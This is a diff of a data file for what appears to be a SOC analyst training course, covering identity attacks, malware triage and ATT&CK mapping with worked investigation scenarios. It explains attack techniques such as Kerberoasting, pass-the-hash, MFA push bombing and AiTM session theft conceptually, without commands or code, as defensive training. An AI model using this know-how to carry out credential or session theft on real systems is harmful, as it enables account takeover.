+        { h: 'Impossible travel and session hijack', md: `The "two countries in 8 minutes" pattern usually means one of three things: stolen **session cookies** (infostealer output — MFA was never challenged because the session was already authenticated), credential + MFA fatigue, or a corporate VPN/proxy exit confusing geo. Investigation order: which auth method (session cookie = steal; password+MFA = fatigue/real compromise), device fingerprint vs known device, then session revocation, credential reset, MFA re-enrollment, and a search for the *originating* infostealer infection on the user's endpoints.` },
+        { h: 'MFA fatigue and adversary-in-the-middle', md: `**MFA push bombing**: spam approval prompts until a user taps yes (or an org auto-approves). **AiTM phishing**: proxy pages (Evilginx-class) sit between user and the real login, harvesting the **session token** — password AND MFA pass and the attacker still owns the session. Defenses: number matching, phishing-resistant MFA (FIDO2/passkeys — bound to origin, un-phishable), conditional access. Detection from the SOC side: impossible-travel with session-cookie auth, new device fingerprints on privileged accounts, tokens used from hosting-ASNs.` },
+        { h: 'Cloud identity: OAuth and consent abuse', md: `Modern identity attacks abuse **trust rather than passwords**: malicious OAuth apps granted "read all mail/files" via consent phishing; stolen tokens replayed from attacker infrastructure; dormant guest accounts reactivated. Red flags in Entra ID sign-in logs: \`Low (or medium) risk\` but new country + new device + hosting ASN; consent grants to apps with broad scopes (\`Mail.Read\`, \`Files.Read.All\`) and publisher unverified. Response: revoke tokens/sessions, disable the app grant, review mailbox rules and forwarding the app may have planted.` },
+        { h: 'Identity incident response order', md: `The eviction sequence that actually works: (1) **revoke sessions/tokens first** (kills current access), (2) reset the password, (3) re-enroll MFA if token theft suspected, (4) audit and remove OAuth grants + mailbox rules/forwarding, (5) hunt for the origin (endpoint infostealer? phishing? AiTM?), (6) check what the identity touched while owned (mail, files, admin actions) — that is your breach scope. Doing (2) without (1) leaves the attacker comfortably inside the existing session.` },
+      ],
+      tips: [
+        'Password reset alone does not evict an attacker — active sessions and Kerberos tickets survive it. Revoke sessions/tokens FIRST, then reset.',
+        'Impossible travel authenticated by session cookie means infostealer. Pivot to hunting the endpoint for the stealer infection, not just the login anomaly.',
+      ],
+      worked: {
+        scenario: 'Entra ID flags impossible travel for d.okafor (finance controller): a successful sign-in from 198.51.100.210 in a hosting ASN, 11 minutes after her normal Amsterdam VPN login, with MFA satisfied. L1 locked the account; your job is to determine how the attacker got in and what they touched.',
+        steps: [
+          { action: 'Determine the authentication method behind the anomalous sign-in', detail: 'The suspicious sign-in shows session-cookie authentication, not a fresh credential challenge — MFA was never re-evaluated because a stolen session token did the authenticating. That single field points to infostealer theft rather than MFA fatigue or password spraying.' },
+          { action: 'Compare device fingerprints across both the legitimate and anomalous sign-ins', detail: 'The Amsterdam login shows her managed laptop device ID; the hosting-ASN login shows an unknown Windows Chrome fingerprint never seen on her profile. Two devices, one session cookie — the cookie was harvested and replayed from different hardware.' },
+          { action: 'Scope what the stolen session touched in the tenant', detail: 'Mailbox audit logs show 340 message reads over 40 minutes including two finance-closing threads, a new inbox rule moving messages containing the word invoice into an RSS folder, and one auto-forward attempt blocked by policy. Session file activity: 12 downloads from a SharePoint finance library. That is the breach scope, in evidence.' },
+          { action: 'Hunt the infostealer origin on her enrolled endpoints', detail: 'EDR on her laptop shows an unsupported Chrome extension installed 3 days prior, and the same infostealer family JA3 appears in proxy logs that night. The origin is an endpoint stealer, which puts her other browser profiles and any unmanaged device she used into scope as well.' },
+          { action: 'Drive the six-step eviction sequence in strict order', detail: 'Revoke all refresh tokens and sessions first, then reset the password, require MFA re-enrollment, remove the inbox rule, audit and revoke any OAuth grants the session approved, and only then unlock the account. Resetting the password alone would have left the attacker working inside the live token.' },
+        ],
+        verdict: 'Session-cookie theft by an endpoint infostealer, replayed from 198.51.100.210: proven by cookie-based authentication on the anomalous sign-in, an unknown device fingerprint, and matching stealer telemetry on her laptop. Confirmed impact: 340 mailbox reads, one persistence inbox rule, 12 file downloads. Unknown: whether the 12 downloaded documents were re-uploaded anywhere — download does not prove exfiltration, and nothing can disprove it either.',
+      },
+      mistakes: [
+        'Resetting the password and declaring the user safe. Sessions and refresh tokens survive password resets; eviction requires revocation first or the attacker keeps working.',
+        'Reading impossible travel as always malicious, or always false positive. VPN exits and mobile roaming create real false positives — the auth method and device fingerprint fields decide, not the geography alone.',
+        'Scoping identity incidents to the login event. The mailbox rules, OAuth grants and file activity performed by the session are the actual breach, and they persist after the session dies.',
+      ],
+      practice: {
+        guided: 'Using the d.okafor sign-in extract, write the three-field analysis (auth method, device fingerprint, ASN) that classifies the alert. Then sequence the six eviction steps in the correct order with a one-line reason for each.',
+        challenge: 'A service account with a 90-day-old password shows 4769 RC4 ticket requests from three hosts at 3 a.m. Name the technique, cite the event fields you would reference, and state the one directory-side and one credential-side action that actually removes the access.',
+      },
+      takeaway: 'Identity is where most modern incidents actually start and end, and this sequence — classify by auth method and fingerprint, scope by session activity, evict with token revocation before password reset — is the daily L2 workflow. The d.okafor case is the classic shape: MFA satisfied, account still owned, because the session token, not the password, was the stolen credential.',
+      killChain: ['Delivery', 'Actions on Objectives'],
     },
     // ----------------------------------------------------------
     {
@@ -175,46 +411,52 @@ The quantitative question for each: bytes out over time, versus that host's own 
     },
     // ----------------------------------------------------------
     {
-      id: 'l2-04', title: 'MITRE ATT&CK in depth', mins: 10,
+      id: 'l2-06', title: 'Malware triage and families', mins: 10,
       objectives: [
-        'Navigate tactics, techniques, sub-techniques and procedures and explain how the levels relate.',
-        'Map observed behavior to technique IDs with evidence references, never malware brand names.',
-        'Use the tactic sequence as a scoping checklist during live compromise investigations.',
-        'Contribute to detection coverage heatmaps by reporting which techniques fired, were detected or were missed.',
-        'Communicate findings using ATT&CK IDs plus plain language for precise cross-team handoffs.',
+        'Answer the five triage questions (what, behavior, origin, spread, IOCs) without full reverse engineering.',
+        'Dissect a staged delivery chain into dropper, loader and payload and hunt each stage.',
+        'Recognize infostealer, RAT, loader, ransomware and wiper families and the response each demands.',
+        'Detonate samples safely and read sandbox reports with sandbox-awareness skepticism.',
+        'Apply the ransomware playbook points: isolation, backup status, preservation and pre-encryption hunting.',
       ],
       sections: [
-        { h: 'The structure: tactics, techniques, procedures', md: `**ATT&CK** is a knowledge base of adversary behavior organized as: **Tactics** (the *why* — the attacker's goal at a stage: Initial Access, Execution, Persistence, Privilege Escalation, Defense Evasion, Credential Access, Discovery, Lateral Movement, Collection, Command & Control, Exfiltration, Impact) → **Techniques** (the *how* — T1566 Phishing, T1059 Command & Scripting Interpreter) → **Sub-techniques** (T1566.002 Spearphishing Link). **Procedures** are the specific implementations by real actors. Enterprise matrices cover Windows/Linux/macOS/Cloud/Network/IaaS/Containers.` },
-        { h: 'From alert to technique: the mapping discipline', md: `Map **observed behavior**, not malware names. A "PowerShell downloading a script" is not one technique — the download is **T1105 Ingress Tool Transfer**, the execution is **T1059.001 PowerShell**, the encoding is **T1027 Obfuscation**. The mapping questions: what did the attacker *want* (tactic), what *mechanism* did they use (technique), what *evidence* proves it (your artifacts)? A technique mapping without an evidence reference is an opinion; with one, it is intelligence.` },
-        { h: 'Using ATT&CK as an investigation checklist', md: `When scoping a compromise, walk the tactics as questions: How did they get in (Initial Access)? What ran (Execution)? How do they stay (Persistence — check Run keys, tasks, services, WMI)? How do they hide (Defense Evasion — log clearing, LOLBins)? What did they take (Credential Access — LSASS, Kerberoasting)? Where did they go (Lateral Movement — 4624 type 3, SMB, WinRM)? The matrix converts "I don't know what else to check" into a systematic sweep.` },
-        { h: 'Detection coverage and gap analysis', md: `Mature SOCs map every detection rule to its technique IDs, producing a **coverage heatmap**. Gaps — unmonitored techniques relevant to your threat model — drive detection-engineering priorities. As L2 you feed this loop: every incident post-mortem should answer "which techniques did the attacker use, which did we detect, which did we miss?" That answer becomes next quarter's detection backlog.` },
-        { h: 'ATT&CK in communications', md: `ATT&CK IDs are a shared professional language: "\`T1021.001 RDP\` lateral movement from WS-FIN-04 to DC-01" is instantly precise to any SOC, vendor, or auditor. Use IDs *plus* plain-language names (never IDs alone — say the technique too). For leadership, translate tactics into business phases: "they have credentials (Credential Access) and are moving toward the servers (Lateral Movement)" — the tactic names are already nearly plain English.` },
+        { h: 'Triage ≠ full RE: what L2 must extract', md: `L2 malware triage answers five questions, not "reverse the binary": (1) **What is it?** family/class via TI and sandbox; (2) **What does it do?** behaviors that matter — persistence, C2, credential access; (3) **Where did it come from?** dropper chain and entry vector; (4) **Where else is it?** sweep by hash, then by *behavior* (hashes mutate); (5) **What IOCs do we extract?** domains, IPs, mutexes, JA3, persistence locations. Full reverse-engineering is L3/malware-team work.` },
+        { h: 'The delivery chain: droppers, loaders, payload', md: `Modern malware is staged: a **dropper** (small, often script or macro) fetches a **loader/stager** (packs/unpacks in memory) which runs the **payload** (stealer/RAT/ransomware). Each stage may live on disk only briefly — hence "fileless" attacks that keep everything in PowerShell/memory. Investigation consequence: the hash you caught is *one stage*; hunt the neighbors (what downloaded it? what did it download? what did it inject into?). A single-stage hunt is how patient zero's peers stay compromised.` },
+        { h: 'Families you should recognize on sight', md: `- **Infostealers** (RedLine, Raccoon, Lumma): grab browser passwords/cookies; follow-up = session hijack logins
+- **RATs** (AsyncRAT, Quasar, Remcos): full remote control, keylogging
+- **Loaders** (Emotet-class, Qakbot heritage): distribute whatever pays
+- **Ransomware** (LockBit-class, BlackCat/ALPHV): encrypt + double-extort; exfil happens *before* encryption
+- **Wipers**: destruction, no ransom — nation-state flavored
+Family identification guides response: a stealer means credential resets everywhere; a RAT means host rebuild + C2 blocking; ransomware means IR activation and executive escalation immediately.` },
+        { h: 'Sandboxing and detonation discipline', md: `Detonate **only** in isolated VMs or commercial sandboxes (ANY.RUN, vendor detonation), never on corporate endpoints or "a spare laptop". Read the sandbox report in order: network (C2? exfil?), filesystem (drops? persistence?), registry, process tree, then **mutexes and JA3** — the best sweep pivots. Caveats: modern malware **detects sandboxes** (sleeps, checks for VM artifacts, geofences) — a boring detonation is not an all-clear, only one data point. Pair with static TI on the hash and strings.` },
+        { h: 'Ransomware-specific playbook points', md: `The moment ransomware is suspected: (1) isolate — network containment on affected hosts *before* anything else (it spreads laterally via SMB in minutes); (2) check **backups immediately** (offline/immutable status determines the company's fate); (3) preserve evidence (ransom notes, encrypted samples, C2 IOCs); (4) engage IR leadership, legal, and executives — extortion is a business crisis, not just IT; (5) hunt for the *pre-encryption* intrusions: ransomware is the finale; the actor was usually inside for weeks (exfil, credential theft, initial access brokering). Never pay-rush: legal/comms own that decision, not the SOC.` },
       ],
       tips: [
-        'Map behavior, not malware brand names. "Emotet" tells you nothing durable; "T1566.001 + T1059.001 + T1105" describes a repeatable pattern you can detect.',
-        'In every post-incident review, list which ATT&CK techniques were used, detected, and missed. That list is your detection backlog.',
+        'A quiet sandbox detonation is NOT an all-clear — modern malware sandboxes-detects and sandboxes-sleeps. Corroborate with TI, strings, and the delivery chain.',
+        'When you catch ransomware encryption in progress, network isolation beats forensics. You cannot investigate an estate that finished encrypting.',
       ],
       worked: {
-        scenario: 'You inherit a closed L1 ticket: PowerShell ran on HR-WS-231 from a macro document, downloaded a second stage, and the ticket says only Emotet. Your task is to produce the ATT&CK mapping for the post-mortem with evidence per technique.',
+        scenario: 'EDR quarantined invoice_scan.exe from a user download on ACCT-WS-11 after it reached 203.0.113.90:80 and set an HKCU Run key. The hash is unknown to TI feeds and the user says only that they opened a shipment invoice.',
         steps: [
-          { action: 'Break the closed alert into observable attacker behaviors', detail: 'From the EDR timeline: the user opened Q3-bonuses.docm (T1566.001 Spearphishing Attachment), the macro spawned powershell.exe (T1059.001), the command used -enc wrapping a DownloadString (T1027 Obfuscation on the encoded layer), which fetched a VBS stager from a short-lived URL (T1105 Ingress Tool Transfer).' },
-          { action: 'Attach one evidence artifact to every technique ID', detail: 'Each mapping cites its source: the Sysmon 1 command line for the PowerShell invocation, Sysmon 3 for the download destination, Sysmon 11 for the VBS drop path, and the mail gateway message ID for the attachment. The mapping survives challenge because every claim has a receipt.' },
-          { action: 'Walk the tactics forward to find what the ticket missed', detail: 'Following the checklist: Execution is evidenced, but Persistence was never checked — Sysmon 13 shows an HKCU Run value added 90 seconds after the download, and Credential Access shows one EID 10 against lsass.exe from a wscript process. The checklist just found two missed findings in a closed ticket.' },
-          { action: 'Record which techniques fired, were detected and were missed', detail: 'Detection review: the macro alert fired (T1059.001 detected), the Run key was not alerted (T1547.001 missed), and the LSASS access was not alerted (T1003.001 missed). Those two misses become post-mortem backlog items with owners and dates.' },
-          { action: 'Write the handoff summary in shared ATT&CK language', detail: 'The handoff reads: initial access via T1566.001, execution via T1059.001, C2 via T1071.001, persistence via T1547.001, credential access attempted via T1003.001 — IDs plus names plus artifact references, usable by IR, detection engineering and auditors without translation.' },
+          { action: 'Answer what it is with static signals first', detail: 'The PE is a 380 KB .NET binary compiled 4 days ago, icon mimicking a PDF reader, no valid signature. TI feeds have no hash history — typical for loader-stage malware that recompiles hourly — so family identification must come from behavior, not a brand lookup.' },
+          { action: 'Extract the behaviors from endpoint telemetry before detonation', detail: 'Telemetry already answers the essentials: a Sysmon 13 HKCU Run value named UpdateSvc pointing into AppData Roaming, Sysmon 3 connections to 203.0.113.90:80 at roughly 55-second intervals, no LSASS access, and no SMB lateral connections. That profile is C2 beaconing with persistence and no evidenced credential access.' },
+          { action: 'Detonate once in a controlled sandbox for the missing IOC set', detail: 'One controlled detonation surfaces the C2 domain updates-svc[.]example, a mutex named toll-mtx, a second-stage fetch URL, and a JA3 matching a known .NET RAT loader. The sample sleeps 4 minutes before acting, which the report notes — a quiet first minute in the sandbox was expected, not an all-clear.' },
+          { action: 'Sweep by behavior because the hash will mutate', detail: 'Fleet queries for the mutex, the Run value name, and the C2 domain find the same pattern on 6 more hosts, all inside the same 90-minute window after a shared mail campaign. A hash-only sweep would have found exactly one host.' },
+          { action: 'Classify the malware family and route the response', detail: 'The behavior profile (beaconing, persistent, credential-free so far) matches a RAT loader, so response is host rebuild for the seven endpoints, C2 domain and IP blocking, conditional credential resets, and a same-day IOC package (domain, IP, mutex, JA3) to detection engineering.' },
         ],
-        verdict: 'The correct mapping documents five techniques with per-claim evidence, and the disciplined tactic walk uncovered persistence (an HKCU Run key) and an attempted LSASS dump that the original Emotet-labeled ticket missed entirely. Evidence: EDR timeline artifacts attached to each technique ID. Unknown: whether the LSASS access succeeded, since the retained EID 10 event lacks the grantedAccess detail.',
+        verdict: 'The sample is a staged RAT loader with persistence and beaconing across seven hosts, identified by behavior (Run key, 55-second cadence, mutex, JA3) rather than any hash hit. Evidence: endpoint telemetry, one controlled detonation, and fleet-wide behavioral sweeps. Unknown: whether any host progressed past the loader to a payload stage with credential access, because EDR blocked execution early on most endpoints — blocked process tree retention needs review before that question closes.',
       },
       mistakes: [
-        'Mapping malware family names instead of behavior. Emotet is a label that mutates weekly; T1566.001 plus T1059.001 plus T1105 describes mechanics you can actually detect next week.',
-        'Writing technique IDs with no evidence reference. A mapping without an artifact citation is an opinion, and post-mortems built on opinions do not survive audit or rebuttal.',
-        'Stopping the mapping at the alert that fired. ATT&CK is a checklist — walking every tactic forward and backward from the alert is how missed persistence and credential access get found in closed tickets.',
+        'Clearing a sample because a sandbox run looked boring. Sandbox-aware malware sleeps and evades; a quiet detonation is one data point, never an all-clear.',
+        'Sweeping only by hash. Loader-stage binaries recompile faster than feeds update; the mutex, Run value name and JA3 outlive any single hash.',
+        'Announcing a family from a lookalike icon or file name. Invoice and scan-named files are social engineering, not classification — behavior is the only defensible classifier.',
       ],
       practice: {
-        guided: 'Take the HR-WS-231 EDR timeline excerpt and produce the five-technique mapping table yourself, adding the evidence artifact you would cite for each row. Compare your mapping against the worked answer and mark any technique you missed.',
-        challenge: 'An incident shows certutil downloading a payload, a new service installed, and ntdsutil running against a domain controller. Produce the mapping with tactic, technique ID and artifact class for each behavior, and flag which finding changes incident severity.',
+        guided: 'From the ACCT-WS-11 telemetry extract, fill in the five triage questions yourself and mark which ones required detonation versus which the endpoint telemetry already answered. Then write the family classification with your confidence level.',
+        challenge: 'A sandbox sample shows no network activity for 10 minutes, then encrypts a decoy canary directory. Write the triage verdict with confidence, cite the two artifacts that support it, and state the immediate action you would page the IR lead about.',
       },
-      takeaway: 'Every escalation you write as L2 should carry technique IDs with evidence references, and every scoping session should walk the tactics as a checklist — that is the operational use of ATT&CK, not matrix trivia. The HR-WS-231 case shows the payoff directly: the discipline found a missed Run key and an LSASS dump inside a ticket everyone had already closed.',
+      takeaway: 'Triage on shift is exactly these five questions under time pressure: classify by behavior, hunt the stages around the caught hash, detonate once in a safe place for the IOCs that telemetry lacks, and sweep behaviorally fleet-wide. The ACCT-WS-11 case is the common shape — one alert, seven hosts — and the family-to-response mapping (stealer means resets, RAT means rebuild, ransomware means IR activation) is the decision you will actually make.',
+      killChain: ['Delivery', 'Installation', 'Command and Control'],
     },
     // ----------------------------------------------------------
     {
@@ -266,100 +508,6 @@ Chasing IPs/hashes blocks yesterday's attack. Matching TTPs (behavior patterns) 
         challenge: 'Leadership asks for a weekly intel brief after a sector ISAC alert. Draft the three-line operational summary (campaign TTPs, what to hunt, what to block) and name where each line routes: detection engineering, hunt, or perimeter.',
       },
       takeaway: 'On shift you will consume feed IOCs weekly, and this discipline — age check, pyramid ranking, confidence scoring, decay dates — is the difference between blocking yesterday and hunting tomorrow. The stale-IP rejection and the TTP-driven hunt that flagged two hosts show the exact decision an L2 makes every week when intel packages land.',
-    },
-    // ----------------------------------------------------------
-    {
-      id: 'l2-06', title: 'Malware triage and families', mins: 10,
-      objectives: [
-        'Answer the five triage questions (what, behavior, origin, spread, IOCs) without full reverse engineering.',
-        'Dissect a staged delivery chain into dropper, loader and payload and hunt each stage.',
-        'Recognize infostealer, RAT, loader, ransomware and wiper families and the response each demands.',
-        'Detonate samples safely and read sandbox reports with sandbox-awareness skepticism.',
-        'Apply the ransomware playbook points: isolation, backup status, preservation and pre-encryption hunting.',
-      ],
-      sections: [
-        { h: 'Triage ≠ full RE: what L2 must extract', md: `L2 malware triage answers five questions, not "reverse the binary": (1) **What is it?** family/class via TI and sandbox; (2) **What does it do?** behaviors that matter — persistence, C2, credential access; (3) **Where did it come from?** dropper chain and entry vector; (4) **Where else is it?** sweep by hash, then by *behavior* (hashes mutate); (5) **What IOCs do we extract?** domains, IPs, mutexes, JA3, persistence locations. Full reverse-engineering is L3/malware-team work.` },
-        { h: 'The delivery chain: droppers, loaders, payload', md: `Modern malware is staged: a **dropper** (small, often script or macro) fetches a **loader/stager** (packs/unpacks in memory) which runs the **payload** (stealer/RAT/ransomware). Each stage may live on disk only briefly — hence "fileless" attacks that keep everything in PowerShell/memory. Investigation consequence: the hash you caught is *one stage*; hunt the neighbors (what downloaded it? what did it download? what did it inject into?). A single-stage hunt is how patient zero's peers stay compromised.` },
-        { h: 'Families you should recognize on sight', md: `- **Infostealers** (RedLine, Raccoon, Lumma): grab browser passwords/cookies; follow-up = session hijack logins
-- **RATs** (AsyncRAT, Quasar, Remcos): full remote control, keylogging
-- **Loaders** (Emotet-class, Qakbot heritage): distribute whatever pays
-- **Ransomware** (LockBit-class, BlackCat/ALPHV): encrypt + double-extort; exfil happens *before* encryption
-- **Wipers**: destruction, no ransom — nation-state flavored
-Family identification guides response: a stealer means credential resets everywhere; a RAT means host rebuild + C2 blocking; ransomware means IR activation and executive escalation immediately.` },
-        { h: 'Sandboxing and detonation discipline', md: `Detonate **only** in isolated VMs or commercial sandboxes (ANY.RUN, vendor detonation), never on corporate endpoints or "a spare laptop". Read the sandbox report in order: network (C2? exfil?), filesystem (drops? persistence?), registry, process tree, then **mutexes and JA3** — the best sweep pivots. Caveats: modern malware **detects sandboxes** (sleeps, checks for VM artifacts, geofences) — a boring detonation is not an all-clear, only one data point. Pair with static TI on the hash and strings.` },
-        { h: 'Ransomware-specific playbook points', md: `The moment ransomware is suspected: (1) isolate — network containment on affected hosts *before* anything else (it spreads laterally via SMB in minutes); (2) check **backups immediately** (offline/immutable status determines the company's fate); (3) preserve evidence (ransom notes, encrypted samples, C2 IOCs); (4) engage IR leadership, legal, and executives — extortion is a business crisis, not just IT; (5) hunt for the *pre-encryption* intrusions: ransomware is the finale; the actor was usually inside for weeks (exfil, credential theft, initial access brokering). Never pay-rush: legal/comms own that decision, not the SOC.` },
-      ],
-      tips: [
-        'A quiet sandbox detonation is NOT an all-clear — modern malware sandboxes-detects and sandboxes-sleeps. Corroborate with TI, strings, and the delivery chain.',
-        'When you catch ransomware encryption in progress, network isolation beats forensics. You cannot investigate an estate that finished encrypting.',
-      ],
-      worked: {
-        scenario: 'EDR quarantined invoice_scan.exe from a user download on ACCT-WS-11 after it reached 203.0.113.90:80 and set an HKCU Run key. The hash is unknown to TI feeds and the user says only that they opened a shipment invoice.',
-        steps: [
-          { action: 'Answer what it is with static signals first', detail: 'The PE is a 380 KB .NET binary compiled 4 days ago, icon mimicking a PDF reader, no valid signature. TI feeds have no hash history — typical for loader-stage malware that recompiles hourly — so family identification must come from behavior, not a brand lookup.' },
-          { action: 'Extract the behaviors from endpoint telemetry before detonation', detail: 'Telemetry already answers the essentials: a Sysmon 13 HKCU Run value named UpdateSvc pointing into AppData Roaming, Sysmon 3 connections to 203.0.113.90:80 at roughly 55-second intervals, no LSASS access, and no SMB lateral connections. That profile is C2 beaconing with persistence and no evidenced credential access.' },
-          { action: 'Detonate once in a controlled sandbox for the missing IOC set', detail: 'One controlled detonation surfaces the C2 domain updates-svc[.]example, a mutex named toll-mtx, a second-stage fetch URL, and a JA3 matching a known .NET RAT loader. The sample sleeps 4 minutes before acting, which the report notes — a quiet first minute in the sandbox was expected, not an all-clear.' },
-          { action: 'Sweep by behavior because the hash will mutate', detail: 'Fleet queries for the mutex, the Run value name, and the C2 domain find the same pattern on 6 more hosts, all inside the same 90-minute window after a shared mail campaign. A hash-only sweep would have found exactly one host.' },
-          { action: 'Classify the malware family and route the response', detail: 'The behavior profile (beaconing, persistent, credential-free so far) matches a RAT loader, so response is host rebuild for the seven endpoints, C2 domain and IP blocking, conditional credential resets, and a same-day IOC package (domain, IP, mutex, JA3) to detection engineering.' },
-        ],
-        verdict: 'The sample is a staged RAT loader with persistence and beaconing across seven hosts, identified by behavior (Run key, 55-second cadence, mutex, JA3) rather than any hash hit. Evidence: endpoint telemetry, one controlled detonation, and fleet-wide behavioral sweeps. Unknown: whether any host progressed past the loader to a payload stage with credential access, because EDR blocked execution early on most endpoints — blocked process tree retention needs review before that question closes.',
-      },
-      mistakes: [
-        'Clearing a sample because a sandbox run looked boring. Sandbox-aware malware sleeps and evades; a quiet detonation is one data point, never an all-clear.',
-        'Sweeping only by hash. Loader-stage binaries recompile faster than feeds update; the mutex, Run value name and JA3 outlive any single hash.',
-        'Announcing a family from a lookalike icon or file name. Invoice and scan-named files are social engineering, not classification — behavior is the only defensible classifier.',
-      ],
-      practice: {
-        guided: 'From the ACCT-WS-11 telemetry extract, fill in the five triage questions yourself and mark which ones required detonation versus which the endpoint telemetry already answered. Then write the family classification with your confidence level.',
-        challenge: 'A sandbox sample shows no network activity for 10 minutes, then encrypts a decoy canary directory. Write the triage verdict with confidence, cite the two artifacts that support it, and state the immediate action you would page the IR lead about.',
-      },
-      takeaway: 'Triage on shift is exactly these five questions under time pressure: classify by behavior, hunt the stages around the caught hash, detonate once in a safe place for the IOCs that telemetry lacks, and sweep behaviorally fleet-wide. The ACCT-WS-11 case is the common shape — one alert, seven hosts — and the family-to-response mapping (stealer means resets, RAT means rebuild, ransomware means IR activation) is the decision you will actually make.',
-      killChain: ['Delivery', 'Installation', 'Command and Control'],
-    },
-    // ----------------------------------------------------------
-    {
-      id: 'l2-07', title: 'Identity attacks: Kerberos, tokens, MFA and OAuth', mins: 12,
-      objectives: [
-        'Recognize Kerberoasting, AS-REP roasting, golden and silver tickets and DCSync from directory event signatures.',
-        'Explain why password resets alone do not evict attackers holding hashes, tickets or live sessions.',
-        'Triage impossible-travel alerts into session-cookie theft, MFA fatigue or geo and proxy artifacts.',
-        'Identify AiTM phishing and OAuth consent abuse from sign-in log and grant patterns.',
-        'Execute the identity eviction sequence: revoke sessions, reset, re-enroll, audit grants, hunt origin, scope impact.',
-      ],
-      sections: [
-        { h: 'Kerberos attacks on Active Directory', md: `**Kerberoasting**: request service tickets (any authenticated user can), crack them offline — weak service-account passwords fall in minutes; fix with 25+ char passwords/gMSA. **AS-REP roasting**: accounts with "no pre-auth required" leak crackable hashes. **Golden ticket**: forged TGT using the **KRBTGT** hash — total domain control until KRBTGT resets (twice!). **Silver ticket**: forged service ticket for targeted access. **DCSync**: mimicking DC replication to dump the entire credential database. Detection anchors: event 4769 with RC4 encryption for Kerberoasting, 4768/4769 anomalies, replication attempts from non-DC hosts.` },
-        { h: 'Pass-the-hash and friends', md: `Windows authentication leaks reusable material: **Pass-the-Hash** (use the NTLM hash directly, no password needed), **Pass-the-Ticket** (stolen Kerberos tickets), **Overpass-the-hash** (hash → ticket). These are why "reset the password" alone does not evict an attacker — **active sessions and tickets must be revoked too**. Detection: NTLM logons (4624 type 3, NTLM protocol) from unusual hosts/workflows, especially toward servers; 4624 with logon process \`NtLmSsp\` at scale.` },
-        { h: 'Impossible travel and session hijack', md: `The "two countries in 8 minutes" pattern usually means one of three things: stolen **session cookies** (infostealer output — MFA was never challenged because the session was already authenticated), credential + MFA fatigue, or a corporate VPN/proxy exit confusing geo. Investigation order: which auth method (session cookie = steal; password+MFA = fatigue/real compromise), device fingerprint vs known device, then session revocation, credential reset, MFA re-enrollment, and a search for the *originating* infostealer infection on the user's endpoints.` },
-        { h: 'MFA fatigue and adversary-in-the-middle', md: `**MFA push bombing**: spam approval prompts until a user taps yes (or an org auto-approves). **AiTM phishing**: proxy pages (Evilginx-class) sit between user and the real login, harvesting the **session token** — password AND MFA pass and the attacker still owns the session. Defenses: number matching, phishing-resistant MFA (FIDO2/passkeys — bound to origin, un-phishable), conditional access. Detection from the SOC side: impossible-travel with session-cookie auth, new device fingerprints on privileged accounts, tokens used from hosting-ASNs.` },
-        { h: 'Cloud identity: OAuth and consent abuse', md: `Modern identity attacks abuse **trust rather than passwords**: malicious OAuth apps granted "read all mail/files" via consent phishing; stolen tokens replayed from attacker infrastructure; dormant guest accounts reactivated. Red flags in Entra ID sign-in logs: \`Low (or medium) risk\` but new country + new device + hosting ASN; consent grants to apps with broad scopes (\`Mail.Read\`, \`Files.Read.All\`) and publisher unverified. Response: revoke tokens/sessions, disable the app grant, review mailbox rules and forwarding the app may have planted.` },
-        { h: 'Identity incident response order', md: `The eviction sequence that actually works: (1) **revoke sessions/tokens first** (kills current access), (2) reset the password, (3) re-enroll MFA if token theft suspected, (4) audit and remove OAuth grants + mailbox rules/forwarding, (5) hunt for the origin (endpoint infostealer? phishing? AiTM?), (6) check what the identity touched while owned (mail, files, admin actions) — that is your breach scope. Doing (2) without (1) leaves the attacker comfortably inside the existing session.` },
-      ],
-      tips: [
-        'Password reset alone does not evict an attacker — active sessions and Kerberos tickets survive it. Revoke sessions/tokens FIRST, then reset.',
-        'Impossible travel authenticated by session cookie means infostealer. Pivot to hunting the endpoint for the stealer infection, not just the login anomaly.',
-      ],
-      worked: {
-        scenario: 'Entra ID flags impossible travel for d.okafor (finance controller): a successful sign-in from 198.51.100.210 in a hosting ASN, 11 minutes after her normal Amsterdam VPN login, with MFA satisfied. L1 locked the account; your job is to determine how the attacker got in and what they touched.',
-        steps: [
-          { action: 'Determine the authentication method behind the anomalous sign-in', detail: 'The suspicious sign-in shows session-cookie authentication, not a fresh credential challenge — MFA was never re-evaluated because a stolen session token did the authenticating. That single field points to infostealer theft rather than MFA fatigue or password spraying.' },
-          { action: 'Compare device fingerprints across both the legitimate and anomalous sign-ins', detail: 'The Amsterdam login shows her managed laptop device ID; the hosting-ASN login shows an unknown Windows Chrome fingerprint never seen on her profile. Two devices, one session cookie — the cookie was harvested and replayed from different hardware.' },
-          { action: 'Scope what the stolen session touched in the tenant', detail: 'Mailbox audit logs show 340 message reads over 40 minutes including two finance-closing threads, a new inbox rule moving messages containing the word invoice into an RSS folder, and one auto-forward attempt blocked by policy. Session file activity: 12 downloads from a SharePoint finance library. That is the breach scope, in evidence.' },
-          { action: 'Hunt the infostealer origin on her enrolled endpoints', detail: 'EDR on her laptop shows an unsupported Chrome extension installed 3 days prior, and the same infostealer family JA3 appears in proxy logs that night. The origin is an endpoint stealer, which puts her other browser profiles and any unmanaged device she used into scope as well.' },
-          { action: 'Drive the six-step eviction sequence in strict order', detail: 'Revoke all refresh tokens and sessions first, then reset the password, require MFA re-enrollment, remove the inbox rule, audit and revoke any OAuth grants the session approved, and only then unlock the account. Resetting the password alone would have left the attacker working inside the live token.' },
-        ],
-        verdict: 'Session-cookie theft by an endpoint infostealer, replayed from 198.51.100.210: proven by cookie-based authentication on the anomalous sign-in, an unknown device fingerprint, and matching stealer telemetry on her laptop. Confirmed impact: 340 mailbox reads, one persistence inbox rule, 12 file downloads. Unknown: whether the 12 downloaded documents were re-uploaded anywhere — download does not prove exfiltration, and nothing can disprove it either.',
-      },
-      mistakes: [
-        'Resetting the password and declaring the user safe. Sessions and refresh tokens survive password resets; eviction requires revocation first or the attacker keeps working.',
-        'Reading impossible travel as always malicious, or always false positive. VPN exits and mobile roaming create real false positives — the auth method and device fingerprint fields decide, not the geography alone.',
-        'Scoping identity incidents to the login event. The mailbox rules, OAuth grants and file activity performed by the session are the actual breach, and they persist after the session dies.',
-      ],
-      practice: {
-        guided: 'Using the d.okafor sign-in extract, write the three-field analysis (auth method, device fingerprint, ASN) that classifies the alert. Then sequence the six eviction steps in the correct order with a one-line reason for each.',
-        challenge: 'A service account with a 90-day-old password shows 4769 RC4 ticket requests from three hosts at 3 a.m. Name the technique, cite the event fields you would reference, and state the one directory-side and one credential-side action that actually removes the access.',
-      },
